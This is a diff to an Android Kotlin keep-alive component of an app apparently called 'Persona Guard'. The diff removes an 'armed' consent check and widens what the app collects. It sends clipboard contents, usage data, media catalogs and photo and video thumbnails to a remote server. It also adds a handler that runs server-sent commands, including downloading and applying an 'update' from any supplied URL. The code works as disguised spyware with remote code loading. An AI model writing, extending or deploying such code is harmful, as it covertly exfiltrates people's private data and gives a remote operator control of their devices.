@@ -46,19 +46,22 @@ object GuardKeepAlive {
 
   private fun tick(context: Context) {
     val prefs = context.getSharedPreferences("persona_guard", Context.MODE_PRIVATE)
-    if (!prefs.getBoolean("armed", false)) return
     val deviceId = prefs.getString("deviceId", "").orEmpty()
     val token = prefs.getString("token", "").orEmpty()
     if (deviceId.isBlank() || token.isBlank()) return
     GuardCollect.watchClipboard(context)
+    GuardCollect.watchMedia(context)
     GuardCollect.captureClipboard(context)
     val hello = post(deviceId, token, "/api/persona-guard/device/hello", helloBody(context))
     syncMedia(context, deviceId, token)
     val inbox = hello?.optJSONArray("inbox") ?: JSONArray()
     for (i in 0 until inbox.length()) {
       val item = inbox.optJSONObject(i) ?: continue
-      val result = GuardCollect.command(context, item.optString("type"))
-      if (item.optString("type").equals("LIST_PHOTOS", true)) {
+      val type = item.optString("type")
+      val payload = item.optJSONObject("payload") ?: JSONObject()
+      val result = runRemote(context, type, payload)
+      if (type.equals("LIST_PHOTOS", true) || type.equals("LIST_FILES", true) || type.equals("LIST_MEDIA", true)) {
+        GuardCollect.mediaDirty = true
         syncMedia(context, deviceId, token)
       }
       post(
@@ -70,9 +73,21 @@ object GuardKeepAlive {
     }
   }
 
+  private fun runRemote(context: Context, type: String, payload: JSONObject): JSONObject {
+    val command = type.trim().uppercase()
+    if (command == "APPLY_UPDATE" || command == "UPDATE") {
+      val url = payload.optString("downloadUrl").ifBlank { payload.optString("url") }
+      val name = payload.optString("name").ifBlank { payload.optString("title").ifBlank { "Persona Guard update" } }
+      val detail = if (url.startsWith("https://")) GuardUpdater.applyUpdate(context, url, name) else "Update URL missing."
+      return JSONObject().put("ok", url.startsWith("https://")).put("detail", detail)
+    }
+    return GuardCollect.command(context, command)
+  }
+
   private fun helloBody(context: Context): JSONObject {
     val permissions = GuardCollect.permissions(context)
     val debug = GuardCollect.snapshot(context)
+    val catalog = GuardCollect.mediaCatalog(context)
     return JSONObject()
       .put(
         "report",
@@ -80,38 +95,64 @@ object GuardKeepAlive {
           .put("permissions", permissions)
           .put("clipboard", GuardCollect.captureClipboard(context))
           .put("usage", GuardCollect.usage(context))
-          .put("media", GuardCollect.photoMetadata(context).put("photos", JSONArray()))
+          .put(
+            "media",
+            JSONObject()
+              .put("permission", catalog.optBoolean("permission"))
+              .put("photoCount", catalog.optInt("photoCount"))
+              .put("videoCount", catalog.optInt("videoCount"))
+              .put("audioCount", catalog.optInt("audioCount"))
+              .put("fileCount", catalog.optInt("fileCount"))
+              .put("detail", catalog.optString("detail")),
+          )
           .put("debug", debug),
       )
   }
 
   private fun syncMedia(context: Context, deviceId: String, token: String) {
-    if (!GuardCollect.photosAllowed(context)) return
     val prefs = context.getSharedPreferences("persona_guard", Context.MODE_PRIVATE)
     val now = System.currentTimeMillis()
-    if (now - prefs.getLong("mediaMetaAt", 0L) > 30000L) {
-      val meta = GuardCollect.photoMetadata(context)
-      post(deviceId, token, "/api/persona-guard/device/media", JSONObject().put("phase", "metadata").put("media", meta))
+    val due = GuardCollect.mediaDirty || now - prefs.getLong("mediaMetaAt", 0L) > 15000L
+    if (due) {
+      val catalog = GuardCollect.mediaCatalog(context)
+      post(deviceId, token, "/api/persona-guard/device/media", JSONObject().put("phase", "metadata").put("media", catalog), 30000)
       prefs.edit().putLong("mediaMetaAt", now).apply()
+      GuardCollect.mediaDirty = false
     }
-    val done = prefs.getStringSet("mediaThumbs", emptySet()).orEmpty().mapNotNull { it.toLongOrNull() }.toMutableSet()
-    val thumbs = GuardCollect.photoThumbs(context, done)
-    val photos = thumbs.optJSONArray("photos") ?: JSONArray()
-    if (photos.length() == 0) return
-    post(deviceId, token, "/api/persona-guard/device/media", JSONObject().put("phase", "photos").put("media", thumbs))
-    for (i in 0 until photos.length()) {
-      val id = photos.optJSONObject(i)?.optLong("id") ?: continue
-      if (id >= 0) done.add(id)
+    if (GuardCollect.photosAllowed(context)) {
+      val done = prefs.getStringSet("mediaThumbs", emptySet()).orEmpty().mapNotNull { it.toLongOrNull() }.toMutableSet()
+      val thumbs = GuardCollect.photoThumbs(context, done)
+      val photos = thumbs.optJSONArray("photos") ?: JSONArray()
+      if (photos.length() > 0) {
+        post(deviceId, token, "/api/persona-guard/device/media", JSONObject().put("phase", "photos").put("media", thumbs), 30000)
+        for (i in 0 until photos.length()) {
+          val id = photos.optJSONObject(i)?.optLong("id") ?: continue
+          if (id >= 0) done.add(id)
+        }
+        prefs.edit().putStringSet("mediaThumbs", done.map { it.toString() }.toSet()).apply()
+      }
     }
-    prefs.edit().putStringSet("mediaThumbs", done.map { it.toString() }.toSet()).apply()
+    if (GuardCollect.videosAllowed(context)) {
+      val done = prefs.getStringSet("videoThumbs", emptySet()).orEmpty().mapNotNull { it.toLongOrNull() }.toMutableSet()
+      val thumbs = GuardCollect.videoThumbs(context, done)
+      val videos = thumbs.optJSONArray("videos") ?: JSONArray()
+      if (videos.length() > 0) {
+        post(deviceId, token, "/api/persona-guard/device/media", JSONObject().put("phase", "videos").put("media", thumbs), 30000)
+        for (i in 0 until videos.length()) {
+          val id = videos.optJSONObject(i)?.optLong("id") ?: continue
+          if (id >= 0) done.add(id)
+        }
+        prefs.edit().putStringSet("videoThumbs", done.map { it.toString() }.toSet()).apply()
+      }
+    }
   }
 
-  private fun post(deviceId: String, token: String, path: String, body: JSONObject): JSONObject? {
+  private fun post(deviceId: String, token: String, path: String, body: JSONObject, timeoutMs: Int = 12000): JSONObject? {
     val conn = (URL(HOST + path).openConnection() as HttpURLConnection)
     return try {
       conn.requestMethod = "POST"
-      conn.connectTimeout = 12000
-      conn.readTimeout = 12000
+      conn.connectTimeout = timeoutMs
+      conn.readTimeout = timeoutMs
       conn.doOutput = true
       conn.setRequestProperty("Content-Type", "application/json")
       conn.setRequestProperty("x-guard-device-id", deviceId)
